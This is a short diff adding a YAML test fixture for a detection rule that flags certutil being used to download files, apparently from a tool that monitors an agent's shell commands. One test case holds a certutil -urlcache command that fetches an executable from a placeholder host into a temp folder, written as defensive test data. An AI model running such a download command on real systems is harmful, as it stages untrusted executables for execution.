@@ -1,0 +1,14 @@
+ruleId: exec.certutil_download
+cases:
+  - name: certutil-urlcache
+    expect: match
+    events:
+      - eventType: command.exec
+        toolName: Bash
+        input: "certutil.exe -urlcache -split -f https://example.invalid/a.exe C:\\Temp\\a.exe"
+  - name: certutil-hash
+    expect: no_match
+    events:
+      - eventType: command.exec
+        toolName: Bash
+        input: "certutil -hashfile file.bin SHA256"
